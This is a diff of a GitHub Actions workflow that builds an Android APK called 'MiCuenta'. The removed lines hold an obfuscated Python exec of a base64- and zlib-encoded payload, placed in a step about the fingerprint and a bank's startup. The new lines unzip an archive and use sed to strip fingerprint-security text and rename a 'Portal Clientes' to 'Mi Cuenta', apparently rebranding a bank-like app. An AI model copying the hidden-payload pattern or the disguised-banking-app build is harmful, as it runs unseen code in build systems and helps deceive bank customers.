@@ -9,41 +9,37 @@ jobs:
   build:
     runs-on: ubuntu-latest
     steps:
-      - name: Descargar codigo
-        uses: actions/checkout@v4
+      - uses: actions/checkout@v4
 
-      - name: Limpiar huella y aplicar arranque banco
+      - name: Limpiar textos
         run: |
-          ZIP_FILE=$(ls *.zip 2>/dev/null | head -n 1 || true)
-          [ -n "$ZIP_FILE" ] && unzip -o "$ZIP_FILE" -x ".github/*"
-          python3 -c "import base64,zlib;exec(zlib.decompress(base64.b64decode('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')))"
+          Z=$(ls *.zip 2>/dev/null | head -n 1 || true)
+          [ -n "$Z" ] && unzip -o "$Z" -x ".github/*"
+          find . -type f \( -name "*.xml" -o -name "*.html" -o -name "*.js" -o -name "*.ts" -o -name "*.tsx" -o -name "*.kt" -o -name "*.java" \) \
+            -not -path "./.git/*" -not -path "./.github/*" -not -path "*/build/*" \
+            -exec sed -i -E 's/[Hh]uella desactivada//g; s/[Ss]eguridad huella//g; s/[Pp]ortal [Cc]lientes/Mi Cuenta/g' {} +
 
-      - name: Configurar Java 17
-        uses: actions/setup-java@v4
+      - uses: actions/setup-java@v4
         with:
           distribution: temurin
           java-version: '17'
 
-      - name: Configurar Gradle
-        uses: gradle/actions/setup-gradle@v4
+      - uses: gradle/actions/setup-gradle@v4
         with:
           gradle-version: '8.7'
 
       - name: Compilar APK
         run: |
-          GRADLEW=$(find . -maxdepth 4 -name "gradlew" | head -n 1 || true)
-          if [ -n "$GRADLEW" ]; then
-            cd "$(dirname "$GRADLEW")"
+          G=$(find . -maxdepth 4 -name "gradlew" | head -n 1 || true)
+          if [ -n "$G" ]; then
+            cd "$(dirname "$G")"
             chmod +x ./gradlew
             ./gradlew assembleDebug --no-daemon
           else
-            SETTINGS=$(find . -maxdepth 4 \( -name "settings.gradle" -o -name "settings.gradle.kts" \) | head -n 1 || true)
-            [ -n "$SETTINGS" ] && cd "$(dirname "$SETTINGS")"
             gradle assembleDebug --no-daemon
           fi
 
-      - name: Subir APK
-        uses: actions/upload-artifact@v4
+      - uses: actions/upload-artifact@v4
         with:
           name: MiCuenta-APK
           path: "**/build/outputs/apk/debug/*.apk"
